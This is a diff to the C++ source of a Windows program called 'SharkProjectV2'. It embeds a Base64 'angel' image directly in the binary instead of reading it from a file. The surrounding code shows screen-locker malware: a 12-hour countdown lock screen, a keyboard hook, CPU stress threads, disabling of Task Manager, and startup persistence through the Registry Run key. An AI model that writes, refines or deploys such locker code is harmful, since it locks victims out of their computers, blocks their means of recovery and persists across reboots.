@@ -13,6 +13,8 @@
 #include <cctype>
 #include <wincrypt.h>
 
+#include "angel_data.h" // Твоя вшитая картинка (Base64)
+
 #pragma comment(lib, "gdiplus.lib")
 #pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "crypt32.lib")
@@ -22,13 +24,13 @@
 using namespace Gdiplus;
 
 HWND hMainWnd, hEdit, hBtn;
-int secondsLeft = 43200;
+int secondsLeft = 43200; // 12 часов
 bool unlocked = false;
 HHOOK hKeyboardHook;
 std::atomic<bool> stressRunning(true);
 std::vector<std::thread> stressThreads;
 
-int phase = 0;
+int phase = 0; // 0 - глитч, 1 - ангел, 2 - черный экран ввода
 ULONGLONG phaseStart = 0;
 
 GdiplusStartupInput gdiplusStartupInput;
@@ -38,10 +40,8 @@ Image* angelImage = nullptr;
 const wchar_t* regPath = L"Software\\Microsoft\\Windows\\CurrentVersion\\Run";
 const wchar_t* appName = L"SharkProjectV2";
 
-std::string ReadBase64FromFile(const std::wstring& path) {
-    std::ifstream f(path, std::ios::binary);
-    if (!f) return "";
-    std::string s((std::istreambuf_iterator<char>(f)), {});
+// Очистка Base64 от пробелов и переносов
+std::string SanitizeBase64(const std::string& s) {
     std::string out;
     for (char c : s) {
         if (isalnum((unsigned char)c) || c == '+' || c == '/' || c == '=') out += c;
@@ -49,8 +49,10 @@ std::string ReadBase64FromFile(const std::wstring& path) {
     return out;
 }
 
-void LoadImageFromBase64(const std::string& b64) {
+void LoadImageFromBase64(const std::string& raw) {
+    std::string b64 = SanitizeBase64(raw);
     if (b64.empty()) return;
+
     DWORD sz = 0;
     if (!CryptStringToBinaryA(b64.c_str(), 0, CRYPT_STRING_BASE64, NULL, &sz, NULL, NULL)) return;
     std::vector<BYTE> data(sz);
@@ -61,6 +63,7 @@ void LoadImageFromBase64(const std::string& b64) {
     void* pMem = GlobalLock(hMem);
     memcpy(pMem, data.data(), data.size());
     GlobalUnlock(hMem);
+
     IStream* stream = NULL;
     if (SUCCEEDED(CreateStreamOnHGlobal(hMem, TRUE, &stream)) && stream) {
         angelImage = Image::FromStream(stream);
@@ -171,12 +174,7 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         SendMessage(hEdit, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
         SendMessage(hBtn, WM_SETFONT, (WPARAM)hFontBtn, TRUE);
 
-        wchar_t exePath[MAX_PATH];
-        GetModuleFileNameW(NULL, exePath, MAX_PATH);
-        std::wstring dir(exePath);
-        dir = dir.substr(0, dir.find_last_of(L"\\/"));
-        std::wstring imgPath = dir + L"\\angel.txt";
-        LoadImageFromBase64(ReadBase64FromFile(imgPath));
+        LoadImageFromBase64(angel_base64_data);
 
         DisableTaskManager();
         AddToStartup();
